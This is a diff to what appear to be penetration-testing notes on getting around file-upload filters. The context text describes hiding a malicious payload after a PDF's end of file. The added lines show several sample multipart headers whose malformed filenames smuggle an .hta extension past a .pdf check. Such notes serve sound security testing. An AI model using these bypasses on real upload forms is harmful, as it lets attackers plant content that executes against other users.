@@ -34,3 +34,35 @@ Don't stop trying to break this just because the basic things failed. Sometimes 
 
 The mime type may need to be modified if they are trying to test that.
 Sometimes they actually test the file type but they don't check for EOF. This is great for us because you can have all the junk you want in a file for jsp, asp, hta, htm, and other types. Recommend opening a web browser, create a tab and navigate to about:blank, then print that file to PDF. Open your favorite text editor, go to the last line in the file and insert your malicious payload. If you are able to create a file that bypasses the filename restrictions, and magic number check, you could potentially get you evil payload to impact other users.
+
+Samples of Content-Disposition
+
+```bash
+-----------------------------13131533331276
+Content-Disposition: form-data; name=uploadFile; filename='evil.hta".pdf'
+Content-Type: text/html
+```
+
+```bash
+-----------------------------13131533331276
+Content-Disposition: form-data; name=uploadFile; filename="evil.hta".pdf"
+Content-Type: text/html
+```
+
+```bash
+-----------------------------13131533331276
+Content-Disposition: form-data; name=uploadFile; filename=evil.hta".pdf
+Content-Type: text/html
+```
+
+```bash
+-----------------------------13131533331276
+Content-Disposition: form-data; name=uploadFile; filename="evil.hta .pdf"
+Content-Type: text/html
+```
+
+```bash
+-----------------------------13131533331276
+Content-Disposition: form-data; name=uploadFile; filename=evil.hta%27.pdf
+Content-Type: text/html
+```
